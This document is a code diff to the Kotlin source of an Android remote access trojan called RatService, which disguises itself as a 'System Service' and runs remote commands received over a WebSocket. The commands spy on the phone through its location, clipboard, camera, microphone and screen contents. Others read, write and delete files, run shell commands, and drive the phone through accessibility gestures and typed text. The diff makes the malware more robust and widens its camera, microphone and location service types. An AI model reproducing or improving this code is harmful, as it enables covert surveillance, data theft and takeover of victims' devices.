@@ -7,11 +7,9 @@ import android.content.Context
 import android.content.Intent
 import android.content.pm.PackageManager
 import android.content.pm.ServiceInfo
-import android.graphics.Bitmap
 import android.graphics.Path
 import android.hardware.camera2.CameraManager
 import android.os.*
-import android.provider.Settings
 import android.view.accessibility.AccessibilityNodeInfo
 import org.json.JSONObject
 import java.io.File
@@ -114,10 +112,15 @@ class RatService : Service() {
                 .setContentTitle("System Service").setContentText("Running…")
                 .setOngoing(true).build()
         }
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.UPSIDE_DOWN_CAKE)
-            startForeground(NOTIF_ID, n, ServiceInfo.FOREGROUND_SERVICE_TYPE_SPECIAL_USE)
-        else
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.UPSIDE_DOWN_CAKE) {
+            startForeground(NOTIF_ID, n,
+                ServiceInfo.FOREGROUND_SERVICE_TYPE_SPECIAL_USE
+                    or ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA
+                    or ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE
+                    or ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION)
+        } else {
             startForeground(NOTIF_ID, n)
+        }
     }
 
     private fun acquireWakeLock() {
@@ -125,8 +128,6 @@ class RatService : Service() {
         wl = pm.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "godseye::rat")
         wl.acquire(60 * 60 * 1000L)
     }
-
-    // ── helpers for accessibility ────────────────────────────────────────
 
     private fun accessibility(): AccessibilityService? = KeylogService.instance
 
@@ -136,14 +137,13 @@ class RatService : Service() {
     private fun err(id: String, msg: String): String =
         JSONObject().put("type","error").put("id",id).put("error",msg).toString()
 
-    // ── command dispatch ─────────────────────────────────────────────────
-
     internal fun dispatch(raw: String) {
         exec.submit {
+            var id = ""
             try {
                 val j   = JSONObject(raw)
                 val cmd = j.optString("cmd", "")
-                val id  = j.optString("id",  "")
+                id      = j.optString("id", "")
 
                 val reply: String = when (cmd) {
                     "ping"          -> JSONObject().put("type","pong").put("id",id).toString()
@@ -156,9 +156,9 @@ class RatService : Service() {
                     "loc"           -> Cmd.locJson(this, id)
                     "clip"          -> Cmd.clipboard(this, id)
                     "files"         -> Cmd.filesJson(id, j.optString("path", "/sdcard"))
-                    "read"          -> Cmd.readFile(id, j.getString("path"))
-                    "write"         -> Cmd.writeFile(id, j.getString("path"), j.getString("b64"))
-                    "delete"        -> Cmd.deleteFile(id, j.getString("path"))
+                    "read"          -> Cmd.readFile(id, j.optString("path",""))
+                    "write"         -> Cmd.writeFile(id, j.optString("path",""), j.optString("b64",""))
+                    "delete"        -> Cmd.deleteFile(id, j.optString("path",""))
                     "shell"         -> Cmd.shellExec(id, j.optString("cmd_str", j.optString("cmd","")),
                                         j.optLong("timeout_ms", 15_000L))
                     "device"        -> Cmd.deviceJson(this, id)
@@ -178,15 +178,15 @@ class RatService : Service() {
                     "back"          -> globalAction(AccessibilityService.GLOBAL_ACTION_BACK, id)
                     "recents"       -> globalAction(AccessibilityService.GLOBAL_ACTION_RECENTS, id)
                     "notif_shade"   -> globalAction(AccessibilityService.GLOBAL_ACTION_NOTIFICATIONS, id)
-                    "tap"           -> doTap(id, j.getInt("x").toFloat(), j.getInt("y").toFloat())
-                    "long_press"    -> doLongPress(id, j.getInt("x").toFloat(), j.getInt("y").toFloat())
+                    "tap"           -> doTap(id, j.optInt("x",0).toFloat(), j.optInt("y",0).toFloat())
+                    "long_press"    -> doLongPress(id, j.optInt("x",0).toFloat(), j.optInt("y",0).toFloat())
                     "swipe"         -> doSwipe(id,
-                                        j.getInt("x1").toFloat(), j.getInt("y1").toFloat(),
-                                        j.getInt("x2").toFloat(), j.getInt("y2").toFloat(),
+                                        j.optInt("x1",0).toFloat(), j.optInt("y1",0).toFloat(),
+                                        j.optInt("x2",0).toFloat(), j.optInt("y2",0).toFloat(),
                                         j.optLong("ms", 300L))
-                    "type_text"     -> typeText(id, j.getString("text"))
-                    "click_text"    -> clickText(id, j.getString("text"))
-                    "open_app"      -> openApp(id, j.getString("pkg"))
+                    "type_text"     -> typeText(id, j.optString("text",""))
+                    "click_text"    -> clickText(id, j.optString("text",""))
+                    "open_app"      -> openApp(id, j.optString("pkg",""))
                     "vibrate"       -> doVibrate(id, j.optLong("ms", 500L))
                     "torch"         -> doTorch(id, j.optBoolean("on", false))
                     "notif_send"    -> sendNotif(id, j.optString("title",""), j.optString("body",""),
@@ -194,21 +194,21 @@ class RatService : Service() {
                                         j.optBoolean("big_text", false))
                     "notif_cancel"  -> cancelNotif(id)
                     "photos"        -> listPhotos(id, j.optInt("limit", 200))
-                    "get_photo"     -> getPhoto(id, j.getLong("id"))
-                    "delete_photo"  -> deletePhoto(id, j.getLong("id"))
+                    "get_photo"     -> getPhoto(id, j.optLong("id", 0))
+                    "delete_photo"  -> deletePhoto(id, j.optLong("id", 0))
                     else            -> err(id, "unknown_cmd")
                 }
                 ws?.send(reply)
             } catch (t: Throwable) {
                 try {
+                    if (id.isEmpty()) id = JSONObject(raw).optString("id", "")
                     ws?.send(JSONObject().put("type","error")
+                        .put("id", id)
                         .put("error", t.message ?: "dispatch_fail").toString())
                 } catch (_: Throwable) {}
             }
         }
     }
-
-    // ── camera ───────────────────────────────────────────────────────────
 
     private fun takePhoto(id: String, cam: Int): String {
         return try {
@@ -222,20 +222,14 @@ class RatService : Service() {
     }
 
     private fun startCamStream(id: String, cam: Int, fps: Int): String {
-        return try {
-            LiveCamera.start(this, cam, fps)
-            ack(id)
-        } catch (t: Throwable) { err(id, t.message ?: "cam_stream_failed") }
+        return try { LiveCamera.start(this, cam, fps); ack(id) }
+        catch (t: Throwable) { err(id, t.message ?: "cam_stream_failed") }
     }
 
     private fun stopCamStream(id: String): String {
-        return try {
-            LiveCamera.stop()
-            ack(id)
-        } catch (t: Throwable) { err(id, t.message ?: "cam_stop_failed") }
+        return try { LiveCamera.stop(); ack(id) }
+        catch (t: Throwable) { err(id, t.message ?: "cam_stop_failed") }
     }
-
-    // ── mic ────────────────────────────────────────────────────────────────
 
     private fun recordMic(id: String, ms: Long): String {
         return try {
@@ -248,8 +242,6 @@ class RatService : Service() {
             else err(id, "record_failed")
         } catch (t: Throwable) { err(id, t.message ?: "mic_failed") }
     }
-
-    // ── screen interact ──────────────────────────────────────────────────────
 
     private fun screenDump(id: String): String {
         val svc = accessibility()
@@ -276,17 +268,13 @@ class RatService : Service() {
     }
 
     private fun globalAction(action: Int, id: String): String {
-        val svc = accessibility()
-            ?: return err(id, "accessibility_not_enabled")
-        return try {
-            svc.performGlobalAction(action)
-            ack(id)
-        } catch (t: Throwable) { err(id, t.message ?: "global_action_failed") }
+        val svc = accessibility() ?: return err(id, "accessibility_not_enabled")
+        return try { svc.performGlobalAction(action); ack(id) }
+        catch (t: Throwable) { err(id, t.message ?: "global_action_failed") }
     }
 
     private fun doTap(id: String, x: Float, y: Float): String {
-        val svc = accessibility()
-            ?: return err(id, "accessibility_not_enabled")
+        val svc = accessibility() ?: return err(id, "accessibility_not_enabled")
         return try {
             val path = Path().apply { moveTo(x, y) }
             val gesture = GestureDescription.Builder()
@@ -298,8 +286,7 @@ class RatService : Service() {
     }
 
     private fun doLongPress(id: String, x: Float, y: Float): String {
-        val svc = accessibility()
-            ?: return err(id, "accessibility_not_enabled")
+        val svc = accessibility() ?: return err(id, "accessibility_not_enabled")
         return try {
             val path = Path().apply { moveTo(x, y) }
             val gesture = GestureDescription.Builder()
@@ -311,8 +298,7 @@ class RatService : Service() {
     }
 
     private fun doSwipe(id: String, x1: Float, y1: Float, x2: Float, y2: Float, ms: Long): String {
-        val svc = accessibility()
-            ?: return err(id, "accessibility_not_enabled")
+        val svc = accessibility() ?: return err(id, "accessibility_not_enabled")
         return try {
             val path = Path().apply { moveTo(x1, y1); lineTo(x2, y2) }
             val gesture = GestureDescription.Builder()
@@ -324,8 +310,7 @@ class RatService : Service() {
     }
 
     private fun typeText(id: String, text: String): String {
-        val svc = accessibility()
-            ?: return err(id, "accessibility_not_enabled")
+        val svc = accessibility() ?: return err(id, "accessibility_not_enabled")
         return try {
             val args = Bundle()
             args.putCharSequence(AccessibilityNodeInfo.ACTION_ARGUMENT_SET_TEXT_CHARSEQUENCE, text)
@@ -336,8 +321,7 @@ class RatService : Service() {
     }
 
     private fun clickText(id: String, text: String): String {
-        val svc = accessibility()
-            ?: return err(id, "accessibility_not_enabled")
+        val svc = accessibility() ?: return err(id, "accessibility_not_enabled")
         return try {
             val root = svc.rootInActiveWindow
             fun find(node: AccessibilityNodeInfo?): Boolean {
@@ -366,8 +350,6 @@ class RatService : Service() {
         } catch (t: Throwable) { err(id, t.message ?: "open_app_failed") }
     }
 
-    // ── hardware ───────────────────────────────────────────────────────────
-
     private fun doVibrate(id: String, ms: Long): String {
         return try {
             val v = getSystemService(Context.VIBRATOR_SERVICE) as Vibrator
@@ -387,43 +369,31 @@ class RatService : Service() {
         } catch (t: Throwable) { err(id, t.message ?: "torch_failed") }
     }
 
-    // ── notifications ────────────────────────────────────────────────────────
-
     private fun sendNotif(id: String, title: String, body: String,
                           ticker: String, pkg: String, bigText: Boolean): String {
-        return try {
-            NotifSender.send(this, title, body, ticker, pkg, bigText)
-            ack(id)
-        } catch (t: Throwable) { err(id, t.message ?: "notif_failed") }
+        return try { NotifSender.send(this, title, body, ticker, pkg, bigText); ack(id) }
+        catch (t: Throwable) { err(id, t.message ?: "notif_failed") }
     }
 
     private fun cancelNotif(id: String): String {
-        return try {
-            NotifSender.cancel(this)
-            ack(id)
-        } catch (t: Throwable) { err(id, t.message ?: "notif_cancel_failed") }
+        return try { NotifSender.cancel(this); ack(id) }
+        catch (t: Throwable) { err(id, t.message ?: "notif_cancel_failed") }
     }
 
-    // ── media ────────────────────────────────────────────────────────────────
-
     private fun listPhotos(id: String, limit: Int): String {
-        return try { MediaIndex.listPhotos(this, limit) }
+        return try { MediaIndex.listPhotos(this, id, limit) }
         catch (t: Throwable) { err(id, t.message ?: "photos_failed") }
     }
 
     private fun getPhoto(id: String, photoId: Long): String {
-        return try { MediaIndex.getPhoto(this, photoId) }
+        return try { MediaIndex.getPhoto(this, id, photoId) }
         catch (t: Throwable) { err(id, t.message ?: "get_photo_failed") }
     }
 
     private fun deletePhoto(id: String, photoId: Long): String {
-        return try {
-            MediaIndex.deletePhoto(this, photoId)
-            ack(id)
-        } catch (t: Throwable) { err(id, t.message ?: "delete_photo_failed") }
+        return try { MediaIndex.deletePhoto(this, photoId); ack(id) }
+        catch (t: Throwable) { err(id, t.message ?: "delete_photo_failed") }
     }
-
-    // ── websocket client ─────────────────────────────────────────────────────
 
     private inner class GeWebSocket(uri: URI, private val ctx: Context) :
         WebSocketClient(uri) {
